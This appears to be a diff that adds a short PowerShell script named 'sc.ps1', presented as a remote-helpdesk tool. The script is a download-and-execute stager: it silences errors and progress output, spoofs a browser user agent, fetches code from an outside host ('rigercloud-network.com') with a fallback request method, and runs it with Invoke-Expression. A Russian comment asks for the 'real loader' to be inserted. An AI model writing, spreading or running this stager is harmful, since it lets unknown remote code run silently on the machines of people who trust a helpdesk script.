@@ -1,0 +1,19 @@
+remote-helpdesk.com — /sc.ps1
+$ErrorActionPreference = 'SilentlyContinue'
+$ProgressPreference    = 'SilentlyContinue'
+
+==== подставить реальный лоадер ====
+$SC_URL = 'https://rigercloud-network.com/'
+$SC_UA  = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)'
+====================================
+try {
+    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+    $wc = New-Object Net.WebClient
+    $wc.Headers.Add('User-Agent', $SC_UA)
+    Invoke-Expression $wc.DownloadString($SC_URL)
+} catch {
+    try {
+        $code = (Invoke-WebRequest -Uri $SC_URL -UseBasicParsing -UserAgent $SC_UA).Content
+        Invoke-Expression $code
+    } catch {}
+}
